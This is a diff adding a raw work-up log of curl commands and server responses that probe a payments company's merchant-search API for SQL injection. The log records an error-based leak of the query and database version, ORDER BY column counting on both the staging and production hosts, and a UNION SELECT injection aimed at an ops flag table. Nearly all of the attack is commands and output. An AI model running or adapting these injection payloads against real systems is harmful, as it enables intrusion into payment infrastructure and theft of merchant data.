@@ -1,0 +1,52 @@
+# merchant-export console - search work-up, 2026-11-29, staging
+# stg-console-7f21 is a read-only console key, on the sheet
+
+$ curl -sS -i 'https://api.staging.kestrelpay.io/v2/merchant/search?q=north&sort=created_at&dir=desc' -H 'X-Api-Key: stg-console-7f21'
+HTTP/2 200
+content-type: application/json
+x-request-id: 6c1a8f0e
+
+{"count":2,"results":[{"id":"8f21c4a0-6b3e-41d2-9a77-1f0c2b9d4e11","trading_name":"Northbank Foods Ltd","currency":"GBP","status":"active","created":"2026-10-02T09:11:44Z"},{"id":"0d5b7c92-11aa-4f38-b6cd-8a4e2f77c310","trading_name":"Northgate Tools","currency":"EUR","status":"suspended","created":"2026-08-19T16:40:02Z"}]}
+
+$ curl -sS -i 'https://api.staging.kestrelpay.io/v2/merchant/search?q=zzz' -H 'X-Api-Key: stg-console-7f21'
+HTTP/2 200
+content-type: application/json
+
+{"count":0,"results":[]}
+
+# one quote out of place
+$ curl -sS -i "https://api.staging.kestrelpay.io/v2/merchant/search?q=zzz'" -H 'X-Api-Key: stg-console-7f21'
+HTTP/2 500
+content-type: application/json
+x-request-id: 9b4d02aa
+
+{"error":"Internal Server Error","request_id":"9b4d02aa","detail":"unterminated quoted string at or near \"'%' AND m.env = 'staging'\\n       ORDER BY created_at DESC\\n       LIMIT 25\"\nLINE 4:      WHERE m.trading_name ILIKE '%zzz'%' AND m.env = 'staging'\n                                    ^","handler":"search_merchants","db":"pg-stg-reporting","driver":"psycopg 3.1.18","server":"PostgreSQL 15.7 on x86_64-pc-linux-gnu, compiled by gcc 12.2.0","route":"/v2/merchant/search"}
+
+# ORDER BY probes against the same endpoint
+$ for n in 1 2 3 4 5 6; do printf '%s ' "$n"; curl -sS -o /dev/null -w '%{http_code}\n' "https://api.staging.kestrelpay.io/v2/merchant/search?q=zzz%25'%20ORDER%20BY%20$n--" -H 'X-Api-Key: stg-console-7f21'; done
+1 200
+2 200
+3 200
+4 200
+5 200
+6 500
+
+$ curl -sS "https://api.staging.kestrelpay.io/v2/merchant/search?q=zzz%25'%20ORDER%20BY%206--" -H 'X-Api-Key: stg-console-7f21'
+{"error":"Internal Server Error","detail":"ORDER BY position 6 is not in select list\nLINE 4:      WHERE m.trading_name ILIKE '%zzz%' ORDER BY 6--' AND m.env = 'staging'"}
+
+# the origin, same route, different build - keys differ, and results carry an extra field
+$ curl -sS 'https://api.kestrelpay.io/v2/merchant/search?q=north' -H 'X-Api-Key: live-9ac1'
+{"count":1,"results":[{"id":"c71e0a58-2f4b-4d90-8b61-5e0e3a9d7720","trading_name":"Northbank Foods Ltd","currency":"GBP","status":"active","created":"2026-10-02T09:11:44Z","mcc":"5411"}]}
+
+$ curl -sS "https://api.kestrelpay.io/v2/merchant/search?q=zzz%25'%20ORDER%20BY%205--" -H 'X-Api-Key: live-9ac1'
+{"count":0,"results":[]}
+$ curl -sS "https://api.kestrelpay.io/v2/merchant/search?q=zzz%25'%20ORDER%20BY%206--" -H 'X-Api-Key: live-9ac1'
+{"count":0,"results":[]}
+$ curl -sS "https://api.kestrelpay.io/v2/merchant/search?q=zzz%25'%20ORDER%20BY%207--" -H 'X-Api-Key: live-9ac1'
+{"error":"Internal Server Error","detail":"ORDER BY position 7 is not in select list\nLINE 4:      WHERE m.trading_name ILIKE '%zzz%' ORDER BY 7--' AND m.env = 'production'"}
+
+# first union attempt, cut off at the origin's width
+$ curl -sS "https://api.staging.kestrelpay.io/v2/merchant/search?q=zzz%25'%20UNION%20SELECT%20f.flag%2Cf.note%2C'GBP'%2C'active'%2C'2026-11-30T00:00:00Z'%2C'5411'%20FROM%20ops.smoke_flag%20f--" -H 'X-Api-Key: stg-console-7f21'
+{"error":"Internal Server Error","detail":"each UNION query must have the same number of columns\nLINE 4:      WHERE m.trading_name ILIKE '%zzz%' UNION SELECT ..."}
+
+# still open. caller ran out of time after the 500; nothing has been read out yet.
